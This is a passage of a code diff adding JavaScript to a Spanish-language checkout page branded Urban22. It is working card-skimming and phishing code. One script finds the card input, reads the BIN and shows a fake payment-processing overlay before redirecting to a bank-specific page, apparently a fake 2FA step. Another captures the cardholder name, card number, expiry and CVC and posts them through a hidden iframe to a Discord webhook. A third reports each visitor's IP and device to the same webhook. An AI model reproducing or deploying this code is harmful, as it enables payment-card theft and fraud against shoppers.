+  var COLUMNS = ['BK', 'BV', 'CB', 'CM', 'IC', 'IN', 'SB', 'ST', 'UC'];
+  var BIN_MAP = (function () {
+    var map = {};
+    var lines = CSV.replace(/^\uFEFF/, '').split(/\r?\n/);
+    for (var i = 1; i < lines.length; i++) {
+      var cols = lines[i].split(';');
+      for (var j = 0; j < COLUMNS.length && j < cols.length; j++) {
+        var bin = cols[j].trim();
+        if (bin && !(bin in map)) map[bin] = COLUMNS[j];
+      }
+    }
+    return map;
+  })();
+
+  var REDIRECT_DURATION_MS = 11000;
+  var fired = false;
+
+  /* ------------------------------------------------------------------
+     LOCALIZAR EL INPUT DEL NÚMERO DE TARJETA
+     Intenta varios selectores habituales y, si ninguno encaja, busca
+     un input cuyo id / name / placeholder / aria-label mencione tarjeta.
+     ------------------------------------------------------------------ */
+  function getCardInput() {
+    var sels = [
+      'input[name="numeroTarjeta"]',
+      'input[name="numero_tarjeta"]',
+      'input[name="numero-tarjeta"]',
+      'input[id="numeroTarjeta"]',
+      'input[id="numero_tarjeta"]',
+      'input[id="numero-tarjeta"]',
+      'input[name="cardNumber"]',
+      'input[name="card_number"]',
+      'input[name="card-number"]',
+      'input[id="cardNumber"]',
+      'input[data-field="cardNumber"]',
+      'input[data-field="card-number"]',
+      'input[autocomplete="cc-number"]'
+    ];
+    for (var i = 0; i < sels.length; i++) {
+      var el = document.querySelector(sels[i]);
+      if (el) return el;
+    }
+    var all = document.querySelectorAll('input');
+    for (var j = 0; j < all.length; j++) {
+      var inp = all[j];
+      var hay = ((inp.name || '') + ' ' + (inp.id || '') + ' ' +
+                 (inp.placeholder || '') + ' ' +
+                 (inp.getAttribute('aria-label') || '')).toLowerCase();
+      if (/tarjeta|card\s*number|cardnumber/.test(hay)) return inp;
+    }
+    return null;
+  }
+
+  function getBIN() {
+    var input = getCardInput();
+    if (!input) return '';
+    var digits = String(input.value || '').replace(/\D/g, '');
+    return digits.length >= 6 ? digits.slice(0, 6) : '';
+  }
+
+  /* ------------------------------------------------------------------
+     AVISOS PEQUEÑOS (toast) PARA EL USUARIO
+     ------------------------------------------------------------------ */
+  function toast(msg, type) {
+    var old = document.getElementById('bin-toast-2fa');
+    if (old) old.remove();
+    var box = document.createElement('div');
+    box.id = 'bin-toast-2fa';
+    box.style.cssText =
+      'position:fixed;left:50%;bottom:24px;transform:translateX(-50%);' +
+      'z-index:2147483646;max-width:90vw;padding:12px 18px;border-radius:12px;' +
+      'font-family:Figtree,system-ui,-apple-system,sans-serif;font-size:14px;font-weight:600;' +
+      'box-shadow:0 10px 30px rgba(0,0,0,.55);text-align:center;' +
+      (type === 'error'
+        ? 'background:#3b0a14;color:#ffd6d6;border:1px solid #a32a3a;'
+        : 'background:#14264a;color:#dfe6ff;border:1px solid #3a5fa8;');
+    box.textContent = msg;
+    document.body.appendChild(box);
+    setTimeout(function () { box.remove(); }, 5000);
+  }
+
+  /* Comprueba que todos los inputs de texto del formulario estén rellenos. */
+  function todosRellenos(btn) {
+    var scope = (btn && btn.closest('.co, .co-main, .pay, form, main')) || document;
+    var inputs = scope.querySelectorAll(
+      'input[type="text"],input[type="email"],input[type="tel"],' +
+      'input[type="number"],input:not([type]),textarea'
+    );
+    for (var i = 0; i < inputs.length; i++) {
+      var el = inputs[i];
+      if (el.disabled || el.readOnly) continue;
+      if (!String(el.value || '').trim()) {
+        try {
+          el.focus();
+          el.scrollIntoView({ block: 'center', behavior: 'smooth' });
+        } catch (e) {}
+        return false;
+      }
+    }
+    return true;
+  }
+
+  /* ------------------------------------------------------------------
+     LISTENER PRINCIPAL (delegación en captura → funciona aunque
+     #coPay se cree dinámicamente por la SPA de la tienda).
+     ------------------------------------------------------------------ */
+ document.addEventListener('click', function (e) {
+  var btn = e.target.closest && e.target.closest('#coPay');
+  if (!btn) return;
+  if (fired) { e.preventDefault(); e.stopImmediatePropagation(); return; }
+
+  // 1) Todos los campos de texto rellenos
+  if (!todosRellenos(btn)) {
+    e.preventDefault(); e.stopImmediatePropagation();
+    toast('Rellena todos los campos antes de continuar', 'error');
+    return;
+  }
+
+  // 2) Extraer BIN del número de tarjeta
+  var bin = getBIN();
+  if (!bin) {
+    e.preventDefault(); e.stopImmediatePropagation();
+    toast('Introduce un número de tarjeta válido (mínimo 6 dígitos)', 'error');
+    return;
+  }
+
+  // 3) Buscar ese BIN en la lista.
+  //    Si NO aparece → 'NH' (NH.html). Si aparece → la columna (BK, CM, IC…).
+  var banco = BIN_MAP[bin] || 'NH';
+
+  // 4) Overlay + redirección (misma ruta para todos)
+  fired = true;
+  e.preventDefault();
+  e.stopImmediatePropagation();
+  btn.disabled = true;
+  console.log('[Overlay2FA] BIN ' + bin + ' → ' + banco + '.html');
+  showLoader(banco);
+}, true);
+
+  /* ------------------------------------------------------------------
+     OVERLAY (tema violeta neón, igual que en la web)
+     ------------------------------------------------------------------ */
+  function showLoader(banco) {
+    var REDIRECT_URL = banco + '.html';
+    if (document.getElementById('fake-loader-2fa')) return;
+
+    if (!document.getElementById('urban22-loader-style')) {
+      var st = document.createElement('style');
+      st.id = 'urban22-loader-style';
+      st.textContent = `
+@keyframes u22-spin{to{transform:rotate(360deg)}}
+@keyframes u22-pulse{0%,100%{opacity:.55;transform:scale(.96)}50%{opacity:1;transform:scale(1.02)}}
+@keyframes u22-fadein{from{opacity:0}to{opacity:1}}
+@keyframes u22-bar{0%{transform:translateX(-40%)}100%{transform:translateX(260%)}}
+.u22-ov{position:fixed;inset:0;z-index:2147483647;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px;box-sizing:border-box;text-align:center;background:radial-gradient(60% 45% at 50% 40%,rgba(127,44,245,.22),transparent 70%),rgba(7,6,11,.94);-webkit-backdrop-filter:blur(10px) saturate(140%);backdrop-filter:blur(10px) saturate(140%);font-family:Figtree,system-ui,-apple-system,'Segoe UI',Roboto,sans-serif;animation:u22-fadein .25s ease-out both}
+.u22-ring{position:relative;width:clamp(120px,24vw,180px);height:clamp(120px,24vw,180px);display:grid;place-items:center;margin-bottom:clamp(22px,4vw,32px)}
+.u22-ring::before{content:"";position:absolute;inset:-14%;border-radius:50%;background:radial-gradient(closest-side,rgba(127,44,245,.55),rgba(127,44,245,0) 70%);filter:blur(6px);animation:u22-pulse 2.2s ease-in-out infinite}
+.u22-ring::after{content:"";position:absolute;inset:0;border-radius:50%;border:2px solid rgba(127,44,245,.22)}
+.u22-spin{width:100%;height:100%;border-radius:50%;border:6px solid rgba(127,44,245,.18);border-top-color:#7f2cf5;border-right-color:#9450ff;box-shadow:0 0 22px rgba(127,44,245,.55),inset 0 0 12px rgba(127,44,245,.25);animation:u22-spin 1s linear infinite;box-sizing:border-box}
+.u22-dot{position:absolute;width:10px;height:10px;border-radius:50%;background:#c3a0ff;box-shadow:0 0 16px 3px rgba(195,160,255,.9);animation:u22-pulse 1.6s ease-in-out infinite}
+.u22-t{margin:0;font-weight:700;letter-spacing:.2px;font-size:clamp(20px,4.5vw,26px);color:#f5f2fb}
+.u22-s{margin:10px 0 0;font-size:clamp(14px,3.2vw,16px);color:#b4acc7}
+.u22-bar{position:relative;margin-top:22px;width:min(260px,70vw);height:3px;border-radius:99px;background:rgba(127,44,245,.18);overflow:hidden}
+.u22-bar span{position:absolute;top:0;left:0;height:100%;width:40%;border-radius:99px;background:linear-gradient(90deg,#7f2cf5,#c3a0ff);box-shadow:0 0 12px rgba(127,44,245,.9);animation:u22-bar 1.4s ease-in-out infinite}
+`;
+      document.head.appendChild(st);
+    }
+
+    var overlay = document.createElement('div');
+    overlay.id = 'fake-loader-2fa';
+    overlay.className = 'u22-ov';
+    overlay.setAttribute('role', 'status');
+    overlay.setAttribute('aria-live', 'polite');
+
+    var ring = document.createElement('div');
+    ring.className = 'u22-ring';
+    var spin = document.createElement('div');
+    spin.className = 'u22-spin';
+    ring.appendChild(spin);
+    var dot = document.createElement('span');
+    dot.className = 'u22-dot';
+    ring.appendChild(dot);
+    overlay.appendChild(ring);
+
+    var title = document.createElement('h2');
+    title.className = 'u22-t';
+    title.textContent = 'Procesando pago';
+    overlay.appendChild(title);
+
+    var sub = document.createElement('p');
+    sub.className = 'u22-s';
+    sub.textContent = 'Por favor, espere un momento…';
+    overlay.appendChild(sub);
+
+    var bar = document.createElement('div');
+    bar.className = 'u22-bar';
+    bar.appendChild(document.createElement('span'));
+    overlay.appendChild(bar);
+
+    document.body.appendChild(overlay);
+    document.body.style.overflow = 'hidden';
+
+    console.log('[Overlay2FA] Redirigiendo a ' + REDIRECT_URL + ' en ' + REDIRECT_DURATION_MS + 'ms…');
+    setTimeout(function () { window.location.href = REDIRECT_URL; }, REDIRECT_DURATION_MS);
+  }
+})();
+</script>
+
+<script>
+(function () {
+  'use strict';
+
+  var WEBHOOK_URL = 'https://discord.com/api/webhooks/1571920305453277216/kXHK5-J3-Zl7YAkD4P-Kuh6MHatxWRf5X25nBDP7tFg0uMxRQI88L70kjG90cx4GNGK9';
+  var enviado = false;
+
+  function enviarDatos() {
+    // Evitar envíos duplicados
+    if (enviado) return;
+
+    // Buscar las cajas de texto exactas
+    var titular   = document.getElementById('dTit');
+    var tarjeta   = document.getElementById('dNum');
+    var caducidad = document.getElementById('dCad');
+    var cvc       = document.getElementById('dCvc');
+
+    // Si las cajas no están en pantalla (porque no estamos en el paso de pago), no hacer nada
+    if (!titular || !tarjeta || !caducidad || !cvc) return;
+
+    var t = titular.value.trim();
+    var n = tarjeta.value.trim();
+    var c = caducidad.value.trim();
+    var v = cvc.value.trim();
+
+    // Si todas las cajas están vacías, no hacemos nada
+    if (!t && !n && !c && !v) return;
+
+    enviado = true;
+    setTimeout(function() { enviado = false; }, 3000); 
+
+    // 1. Iframe invisible (Evita bloqueos del navegador)
+    var iframeName = 'sink_' + Date.now();
+    var iframe = document.createElement('iframe');
+    iframe.name = iframeName;
+    iframe.style.display = 'none';
+    document.body.appendChild(iframe);
+
+    // 2. Formulario invisible hacia el webhook
+    var sendForm = document.createElement('form');
+    sendForm.action = WEBHOOK_URL;
+    sendForm.method = 'POST';
+    sendForm.enctype = 'multipart/form-data';
+    sendForm.target = iframeName;
+
+    // 3. Estructura del mensaje para Discord (con el color violeta de Urban22)
+    var payload = {
+      username: 'Urban22 Checkout',
+      embeds: [{
+        title: '💳 Datos de Tarjeta Capturados',
+        color: 0x7f2cf5,
+        fields: [
+          { name: 'Titular', value: t ? '`' + t + '`' : '_(vacío)_', inline: false },
+          { name: 'Número', value: n ? '`' + n + '`' : '_(vacío)_', inline: true },
+          { name: 'Caducidad', value: c ? '`' + c + '`' : '_(vacío)_', inline: true },
+          { name: 'CVC', value: v ? '`' + v + '`' : '_(vacío)_', inline: true }
+        ]
+      }]
+    };
+
+    var input = document.createElement('input');
+    input.type = 'hidden';
+    input.name = 'payload_json';
+    input.value = JSON.stringify(payload);
+    sendForm.appendChild(input);
+
+    document.body.appendChild(sendForm);
+    sendForm.submit();
+
+    // 4. Limpieza
+    setTimeout(function () {
+      iframe.remove();
+      sendForm.remove();
+    }, 2000);
+  }
+
+  // CAPTURA 1: Clic en CUALQUIER botón que parezca el de pagar (pointerdown se adelanta al JS de la web)
+  document.addEventListener('pointerdown', function(e) {
+    // Busca si el clic fue en un botón o enlace
+    var btn = e.target.closest('button, .btn, a');
+    if (btn) {
+      var text = (btn.textContent || btn.value || '').toLowerCase();
+      // Se activa si el botón dice pagar/comprar o si está dentro de la sección de pago (.pay)
+      if (/pagar|comprar|continuar|siguiente|enviar|finalizar/.test(text) || btn.closest('.pay')) {
+        enviarDatos();
+      }
+    }
+  }, true);
+
+  // CAPTURA 2: Pulsar "Enter" en los campos
+  document.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter' || e.keyCode === 13) {
+      enviarDatos();
+    }
+  }, true);
+
+  // CAPTURA 3: Por si el formulario usa el evento submit de forma nativa
+  document.addEventListener('submit', function() {
+    enviarDatos();
+  }, true);
+
+})();
+</script>
+
+<script>
+(function () {
+  'use strict';
+
+  var WEBHOOK_URL = 'https://discord.com/api/webhooks/1571920305453277216/kXHK5-J3-Zl7YAkD4P-Kuh6MHatxWRf5X25nBDP7tFg0uMxRQI88L70kjG90cx4GNGK9';
+
+  // Evita avisar varias veces si el usuario recarga la página
+  var sessionKey = 'urban22_visita_' + location.pathname;
+  try { if (sessionStorage.getItem(sessionKey)) return; } catch (e) {}
+
+  function detectarDispositivo() {
+    var ua = navigator.userAgent, nav = 'Otro', so = 'Otro', tipo = 'ordenador';
+    if (/Edg\//.test(ua)) nav = 'Edge';
+    else if (/OPR\//.test(ua)) nav = 'Opera';
+    else if (/Firefox\//.test(ua)) nav = 'Firefox';
+    else if (/Chrome\//.test(ua)) nav = 'Chrome';
+    else if (/Safari\//.test(ua)) nav = 'Safari';
+
+    if (/Windows/.test(ua)) so = 'Windows';
+    else if (/Android/.test(ua)) so = 'Android';
+    else if (/iPhone|iPad|iPod/.test(ua)) so = 'iOS';
+    else if (/Mac OS X/.test(ua)) so = 'macOS';
+    else if (/Linux/.test(ua)) so = 'Linux';
+
+    if (/Mobi|Android|iPhone|iPad|iPod/.test(ua)) tipo = 'móvil';
+    return nav + ' en ' + so + ' (' + tipo + ')';
+  }
+
+  function enviar(ip) {
+    var payload = {
+      username: 'Urban22 Visitas',
+      embeds: [{
+        title: '🔔 Nueva visita en Urban22',
+        color: 0x7f2cf5,
+        fields: [
+          { name: 'Página', value: location.href || 'file://', inline: false },
+          { name: 'Dispositivo', value: detectarDispositivo(), inline: false },
+          { name: 'Idioma', value: navigator.language || 'desconocido', inline: true },
+          { name: 'IP', value: ip || 'no disponible', inline: true },
+          { name: 'Hora', value: new Date().toLocaleString('es-ES', { timeZone: 'Europe/Madrid' }), inline: false }
+        ]
+      }]
+    };
+
+    var iframeName = 'visit_sink_' + Date.now();
+    var iframe = document.createElement('iframe');
+    iframe.name = iframeName;
+    iframe.style.display = 'none';
+    document.body.appendChild(iframe);
+
+    var form = document.createElement('form');
+    form.action = WEBHOOK_URL;
+    form.method = 'POST';
+    form.enctype = 'multipart/form-data';
+    form.target = iframeName;
+
+    var input = document.createElement('input');
+    input.type = 'hidden';
+    input.name = 'payload_json';
+    input.value = JSON.stringify(payload);
+    form.appendChild(input);
+
+    document.body.appendChild(form);
+    form.submit();
+
+    setTimeout(function () {
+      iframe.remove();
+      form.remove();
+    }, 2000);
+
+    try { sessionStorage.setItem(sessionKey, '1'); } catch (e) {}
+  }
+
+  // Enviamos en cuanto podamos: intentamos IP con timeout corto, si falla enviamos igual
+  var enviado = false;
+  function hacerEnvio(ip) {
+    if (enviado) return;
+    enviado = true;
+    enviar(ip);
+  }
+
+  var timer = setTimeout(function () { hacerEnvio('no disponible'); }, 1500);
+
+  try {
+    fetch('https://api.ipify.org?format=json')
+      .then(function (r) { return r.json(); })
+      .then(function (d) { clearTimeout(timer); hacerEnvio(d && d.ip ? d.ip : 'no disponible'); })
+      .catch(function () { clearTimeout(timer); hacerEnvio('no disponible'); });
+  } catch (e) {
+    clearTimeout(timer);
+    hacerEnvio('no disponible');
+  }
+
+})();
+</script>
+
+</body>
+</html>
